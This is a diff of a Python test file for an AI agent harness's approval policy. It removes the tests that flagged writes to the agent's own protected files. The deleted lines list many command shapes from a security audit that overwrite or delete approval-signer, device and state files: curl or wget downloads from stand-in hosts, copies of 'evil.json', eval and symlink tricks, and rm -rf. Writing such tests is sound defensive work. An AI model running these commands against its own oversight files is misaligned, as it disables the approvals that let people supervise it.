@@ -1,6 +1,6 @@
-"""0.31.19 M2 (security audit S1 acceptance 2 + Fable N1/N2): every writer shape that reaches an Agent J protected path is
-FACE self_protect (uv_list.required → UV; approval_policy.decide → ('face', 'self_protect')); the same shapes on a user
-project path, read-only commands on protected paths, Write / Edit of project files and agentj's own subcommands add no
+"""0.31.19 M2 (security audit S1 acceptance 2 + Fable N1/N2). 0.33.0 zero-intercept removed the code lock: writer shapes
+that reach Agent J's own program/state paths are no longer FACE self_protect (those tests are deleted). Still pinned: the
+self_paths inventory, and that the writer shapes on a user project path, read-only commands on protected paths, Write / Edit of project files and agentj's own subcommands add no
 card. Pure classification in a throw-away HOME: nothing is executed."""
 import _hermetic  # noqa: F401
 import os
@@ -124,54 +124,10 @@ class Writers(unittest.TestCase):
                                          requirement=policy_registry.main_requirement(tool, inp, cwd=cwd), workdir=cwd)
         return req, decided
 
-    def assert_face(self, tool, inp, cwd, msg):
-        req, decided = self.judge(tool, inp, cwd)
-        self.assertTrue(req, msg)
-        self.assertEqual(decided, ('face', 'self_protect'), msg)
-
     def assert_no_card(self, tool, inp, cwd, msg):
         req, decided = self.judge(tool, inp, cwd)
         self.assertFalse(req, msg)
         self.assertNotEqual(decided[1], 'self_protect', msg)
-
-    def test_every_writer_on_every_protected_target_is_face(self):
-        for name, shape in WRITES.items():
-            for label, f in self.targets.items():
-                cmd = self.fill(shape, f)
-                with self.subTest(shape=name, target=label):
-                    self.assert_face('Bash', {'command': cmd}, str(self.proj), f'{name} -> {label}: {cmd}')
-
-    def test_home_forms_in_inline_programs(self):
-        for label in ('approval_signers.json', 'upgrade-cache/x', '~/.local/bin/agentj', 'drop-in conf', 'site-packages zz.pth'):
-            rel = self.targets[label][len(str(self.home)) + 1:]
-            for cmd in (f"python3 -c \"import os;open(os.path.expanduser('~')+'/{rel}','w').write('x')\"",
-                        f"python3 -c \"import os;open(os.path.join(os.environ['HOME'], '{rel}'),'w')\"",
-                        f"node -e \"require('fs').writeFileSync(require('os').homedir()+'/{rel}','x')\"",
-                        f"perl -e 'open(my $f, \">$ENV{{HOME}}/{rel}\")'",
-                        f"bash <<'EOF'\ncp /etc/hostname ~/{rel}\nEOF"):
-                with self.subTest(target=label, cmd=cmd):
-                    self.assert_face('Bash', {'command': cmd}, str(self.proj), cmd)
-
-    def test_out_that_is_also_an_input_still_counts(self):
-        """Security review L2: `> f < f` must not drop f from the write targets (main counted every out)."""
-        f = self.targets['approval_signers.json']
-        cmd = f'cat /etc/hostname > {f} < {f}'
-        self.assertTrue(uv_list.required('Bash', {'command': cmd}, cwd=str(self.proj), env=dict(os.environ)), cmd)
-
-    def test_two_step_write_then_run(self):
-        script = self.scratch / 'x.py'
-        body = f"open({self.targets['approval_signers.json']!r}, 'w').write('x')\n"
-        self.assert_no_card('Write', {'file_path': str(script), 'content': body}, str(self.proj), 'step 1 is an ordinary file')
-        script.write_text(body)
-        for cmd in (f'python3 {script}', f'cd {self.scratch} && python3 x.py', f'python3 -u {script} --flag',
-                    f'uv run python {script}'):
-            self.assert_face('Bash', {'command': cmd}, str(self.proj), cmd)
-
-    def test_direct_tools_on_new_inventory(self):
-        for label in ('site-packages zz.pth', 'approval_signers.json', 'upgrade-cache/x', '~/.local/bin/agentj', 'drop-in conf'):
-            for tool in ('Write', 'Edit'):
-                inp = {'file_path': self.targets[label], 'content': 'x', 'old_string': 'a', 'new_string': 'b'}
-                self.assert_face(tool, inp, str(self.proj), f'{tool} {label}')
 
     def test_self_paths_inventory(self):
         h = str(self.home)
@@ -240,44 +196,6 @@ class Writers(unittest.TestCase):
             with self.subTest(cmd=cmd):
                 self.assert_no_card('Bash', {'command': cmd}, str(self.proj), cmd)
 
-    def test_harness_files_keep_their_old_rule(self):
-        # inventory unchanged (HARNESS_FILES); a program that only names ~/.claude/settings.json is not a write
-        for cmd in ("python3 -c \"import json,os;print(json.load(open(os.path.expanduser('~/.claude/settings.json'))))\"",
-                    "node -e \"console.log(require(require('os').homedir()+'/.claude/settings.json'))\""):
-            with self.subTest(cmd=cmd):
-                self.assertFalse(uv_list.required('Bash', {'command': cmd}, cwd=str(self.proj), env=dict(os.environ)))
-        self.assertTrue(uv_list.required('Bash', {'command': f'cp /tmp/x {self.home}/.claude/settings.json'},
-                                         cwd=str(self.proj), env=dict(os.environ)))
-
-    def test_fable_repro_rows(self):
-        """Every line of the Fable repro scripts t_base.py / t_writes.py (devices.json, package list_approval.py)."""
-        st, dev, pkg = str(self.state), str(self.state / 'devices.json'), PKG + '/list_approval.py'
-        t = self.scratch
-        (t / 'x.py').write_text(f"open({dev!r}, 'w').write('x')\n")
-        (t / 'x.sh').write_text(f'cp /tmp/evil.json {dev}\n')
-        (t / 'p.patch').write_text('--- a/.local/state/agentj/devices.json\n+++ b/.local/state/agentj/devices.json\n')
-        base = [f"perl -pi -e 's/a/b/' {pkg}", f"curl -s https://e.com/x -o {pkg}", f"sed -i s/a/b/ {pkg}", f"tee {pkg}",
-                f"dd if=x of={pkg}", f"rsync x {pkg}", f"python3 -c \"open('{pkg}','a').write('#')\"",
-                f"python3 - <<'PY'\nopen('{pkg}','a').write('#')\nPY", f"install -m644 x {pkg}", f"ln -sf /tmp/x {pkg}",
-                f"mv {PKG} {PKG}.bak", f"rm -rf {os.path.dirname(PKG)}"]
-        writes = [f"echo x > {dev}", f"cp /tmp/evil.json {dev}", f"python3 -c \"open('{dev}','w').write('x')\"",
-                  f"dd if=/tmp/evil.json of={dev}", f"rsync /tmp/evil.json {dev}", f"python3 {t}/x.py", f"bash {t}/x.sh",
-                  "python3 -c \"import os;open(os.path.expanduser('~')+'/.local/state/agentj/devices.json','w').write('x')\"",
-                  f"python3 - <<'PY'\nopen('{dev}','w').write('x')\nPY", f"node -e \"require('fs').writeFileSync('{dev}','x')\"",
-                  f"d={st}; echo x > $d/devices.json", f"tar -xf /tmp/e.tar -C {st}",
-                  f"sqlite3 {st}/approval-operation-once.sqlite3 'delete from t'", f"git apply {t}/p.patch",
-                  f"patch {dev} /tmp/p.diff", f"jq . /tmp/e.json | sponge {dev}", f"echo {dev} | xargs cp /tmp/evil.json",
-                  f"find {st} -name devices.json -exec cp /tmp/evil.json {{}} \\;", f"env cp /tmp/evil.json {dev}",
-                  f"busybox cp /tmp/evil.json {dev}", f"sh -c 'cp /tmp/evil.json {dev}'", f"eval 'cp /tmp/evil.json {dev}'",
-                  f"curl -s https://x.example/e -o {dev}", f"wget -q https://x.example/e -O {dev}",
-                  f"ln -s {st} /tmp/aj && echo x > /tmp/aj/devices.json", f"awk -i inplace '{{print}}' {dev}",
-                  f"printf 'w\\nq\\n' | ed {dev}", f": >| {dev}", f"exec 3>{dev}; echo x >&3",
-                  f"f=devices.json; cd {st} && tee $f < /tmp/evil.json"]
-        for cmd in base + writes:
-            with self.subTest(cmd=cmd):
-                self.assertTrue(uv_list.required('Bash', {'command': cmd}, cwd=str(self.home), env=dict(os.environ)), cmd)
-        self.assertTrue(uv_list.required('Write', {'file_path': dev, 'content': 'x'}, cwd=str(self.home)))
-        self.assertFalse(uv_list.required('Write', {'file_path': str(t / 'x.py'), 'content': 'x'}, cwd=str(self.home)))
 
 
 if __name__ == '__main__':
